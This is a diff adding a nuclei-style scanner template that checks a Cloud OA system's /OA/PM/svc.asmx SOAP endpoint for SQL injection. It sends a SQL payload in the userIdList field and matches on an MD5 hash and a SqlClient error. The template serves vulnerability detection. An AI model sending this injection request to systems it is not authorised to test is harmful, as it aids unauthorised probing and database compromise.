@@ -1,0 +1,37 @@
+id: cloud-oa-system-sqli
+name: Cloud OA System - SQL Injection
+author: SleepingBag945
+severity: high
+description: cloud OA system /OA/PM/svc.asmx page parameters are not properly filtered, resulting in a SQL injection vulnerability, which can be used to obtain sensitive information in the database.
+tags:
+- cloud
+- cloudoa
+- sqli
+- vuln
+- nuclei
+references:
+- https://github.com/GREENHAT7/pxplan/blob/e2fc04893ca95e177021ddf61cc2134ecc120a8e/xray_pocs/yaml-poc-eqccd-eqccd_oa-sql_injection-CT-456760.yml#L8
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- raw:
+  - "POST /OA/PM/svc.asmx HTTP/1.1\nHost: {{Host}}\nContent-Type: text/xml\n\n<?xml version=\"1.0\" encoding=\"utf-8\"?>\n<soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <soap:Body>\n    <GetUsersInfo xmlns=\"http://tempuri.org/\">\n      <userIdList>LOWER(CONVERT(VARCHAR(32),HashBytes('MD5','999999999'),2))</userIdList>\n    </GetUsersInfo>\n  </soap:Body>\n</soap:Envelope>"
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - System.Data.SqlClient.SqlException
+    - c8c605999f3d8352d7bb792cf3fdb25b
+  - type: word
+    part: header
+    words:
+    - text/xml
+    case-insensitive: true
+  - type: status
+    status:
+    - 500
